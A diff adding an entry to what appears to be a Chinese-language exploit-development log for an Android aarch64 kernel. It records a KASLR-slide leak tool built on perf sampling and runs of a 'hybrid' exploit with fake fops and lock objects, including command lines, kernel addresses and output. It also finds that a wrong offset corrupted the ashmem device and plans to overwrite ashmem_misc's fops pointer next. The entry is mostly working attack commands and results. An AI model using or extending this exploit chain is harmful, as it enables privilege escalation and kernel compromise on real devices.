@@ -11683,3 +11683,46 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
 ⇒ payload 接受外部 base 并算出 slide=0x100000。
 （DRY_OFFSETS 模式不读 KASLR_BASE，dry 里还是 link 地址 —— 用 dry 的地址表判断补丁对错时要注意这点。）
 ```
+
+## A719（round 1309）★★★★★ 拿到正确 KASLR slide 后 hybrid 跑通；同时抓出 TREE_A 偏移错误
+```
+【1) 磁盘清理】/root/tmpwork 有 54 个 dsh-*.apk（每个 ~287MB，共 15G）→ 删掉 53 个，保留最新 1 个。
+  可用空间 5.3G → 20G。
+【2) 64K 粒度 KASLR 泄漏小工具（/tmp/kaslr64k.c，静态 aarch64，已推 /data/local/tmp/gl/kaslr64k）】
+  与 gl12 的 leak_kaslr_slide 相同 perf 采样（CPU_CLOCK period=60，400000 次 getppid），
+  但掩码改成 & ~0xffff（64K）。实测：
+    [k64] n=13684
+    [k64] candidates=30 best_slide=0x1f0000 votes=25404/13684
+    其他候选：0x680000/10580, 0x300000/2825, 0x450000/1007, 0x1ab0000/716, 0x2e0000/523
+  ⇒ 该 boot 的 slide = **0x1f0000**（票王；0x1a980/0x1a900 两个锚点同 block ⇒ 每样本近 2 票，与 25404/13684≈1.86 吻合）
+  ⇒ 运行期 text = 0xffffff8008270000
+【3) 用正确 slide 跑 hybrid_exp32：**首次完整跑通且设备不崩**】
+  holder: LD_PRELOAD=ionstack_n98e.so IONSTACK_KASLR_BASE=0xffffff8008270000 IONSTACK_STAGE=fops-page-hold
+    → hold-ready base=ffffffc0f7a60000 fake_fops=ffffffc0f7a60180 fake_lock=ffffffc0f7a604d0 fake_lock2=ffffffc0f7a65180
+  stage-a: ./hyb32 0xffffff800af55918 0xffffffc0f7a60180 0xffffff800ae1f980 0xffffffc0f7a604d0 0 2000
+    [hybrid32] cmp-requeue ret=-1 errno=35
+    [hybrid32] live-frame prewake ... select_seen=1 wchan=do_select
+    [hybrid32] live-frame wake drop_ok=1 wake_ok=1 copyout_seen=1 wchan=__lock_page_killable returned=0
+    [hybrid32] consumer enter ... consumer returned ret=0 errno=0
+    [hybrid32] stage complete consumed=1 writer_done=1 writer_verified=0 select_ret=157 select_errno=0
+    [hybrid32] holding exploit threads alive for host cleanup
+  stage-b: ./hyb32 0xffffff800af55608 0xffffffc0f7a60180 0xffffff800ae1f980 0xffffffc0f7a65180 0 2000
+    stage complete consumed=1 writer_done=1 writer_verified=0 select_ret=156
+  设备存活（uptime 383→1457，uid 2000, Enforcing）⇒ **KASLR 修好后 hybrid 不再崩**
+【4) ★ 但 TREE_A 偏移是错的，把无关全局打坏了】
+  跑完后 /data/local/tmp/gl/ashmem_probe：open("/dev/ashmem<boot_id>") → fd=-1 errno=19 (ENODEV)
+  而同一 boot 早先实测该路径 open 成功（fd=3）、SET_NAME/SET_SIZE/GET_SIZE 全 OK。
+  ⇒ ashmem miscdevice 被写坏。
+  根因：参考脚本 app_run_g49.sh 用 MISC=BASE+0x2CE51E8, TREE_A=MISC+0x308；
+       我们内核 ashmem_misc = BASE+0x2CE5610（高 0x428），
+       于是 ashmem_misc+0x308 = 0xffffff800ad65918 落进 **sec_abc_driver/dev_attr_* 区**
+       （符号表：ashmem_misc+0x1c8=sec_abc_driver, +0x2c8=abc_hub_driver, +0x388=dev_attr_enable，
+        +0x3a8=dev_attr_bootc_offset）—— 与 ashmem 无关。
+  ⇒ 教训：**参考脚本里凡是 MISC+<偏移> 的表达式都不能直接照搬**，必须用我们自己 syms 的
+     ashmem_misc 做基准重新算。已确认 miscdevice 布局（反汇编 misc_register）：
+        list 在 +0x18（add x21,x0,#0x18; str x21,[x0,#24]/[x0,#32]）
+        fops 在 +0x28（miscdevice.fops）
+     ⇒ 要改 fops：目标 = ashmem_misc+0x28 = 0xffffff800ad65638（+slide）
+       对应 rb_erase 的 parent = 目标-8 = 0xffffff800ad65630（+slide）
+【待办】重启设备恢复干净 ashmem，然后用 ashmem_misc+0x28 作为写目标重跑 hybrid；
+  或先确认 hybrid 的 TREE_A 语义到底是"parent 指针值"还是"目标地址"，再决定传什么。
